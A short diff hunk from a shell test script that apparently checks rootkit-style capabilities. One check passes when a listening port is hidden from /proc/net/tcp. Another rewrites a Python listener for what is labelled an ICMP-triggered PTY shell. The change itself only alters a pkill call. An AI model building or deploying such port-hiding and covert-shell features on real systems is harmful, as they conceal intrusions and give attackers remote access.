@@ -356,7 +356,7 @@ _tf=/sys/kernel/tracing/trace; [ ! -r "$_tf" ] && _tf=/sys/kernel/debug/tracing/
 echo "=== C13 port ==="
 [ "$(sudo -n cat /proc/net/tcp | awk "NR>1{print \$2}" | grep -c :4E1F || true)" = 0 ] && ok hidden || bad visible
 echo "=== C8 ICMP->PTY ==="
-sudo -n pkill -f listen.py 2>/dev/null; sleep 1
+sudo -n pkill listen.py 2>/dev/null; sleep 1
 cat > /tmp/listen.py <<PY
 import socket, time
 srv = socket.socket(); srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
